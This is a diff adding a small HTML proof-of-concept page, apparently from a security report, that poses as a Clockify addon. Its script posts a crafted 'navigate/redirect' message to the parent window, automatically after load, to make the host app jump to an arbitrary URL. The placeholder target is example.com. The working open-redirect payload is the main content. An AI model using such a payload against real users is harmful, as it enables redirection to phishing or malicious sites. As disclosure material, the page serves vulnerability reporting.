@@ -1,0 +1,16 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>H6 Addon PoC</title></head>
+<body style="font-family:sans-serif;padding:20px">
+<h2>H6 Redirect PoC Addon</h2>
+<p>This page runs inside the Clockify addon iframe (source-bound trusted window).</p>
+<button id="go">Send navigate{type:redirect,param:https://example.com/pwned}</button>
+<pre id="log"></pre>
+<script>
+// Clockify Dt$5.listen() accepts messages whose e.source === this iframe.contentWindow.
+// navigate{product:CLOCKIFY,type:redirect,param} -> window.location.href = param (arbitrary).
+var payload = JSON.stringify({action:"navigate",payload:{product:"CLOCKIFY",type:"redirect",param:"https://example.com/pwned-by-h6-addon"}});
+function send(){ parent.postMessage(payload,"*"); document.getElementById('log').textContent+="sent: "+payload+"\n"; }
+document.getElementById('go').onclick=send;
+// auto-fire after load for PoC
+setTimeout(send, 1500);
+</script>
+</body></html>
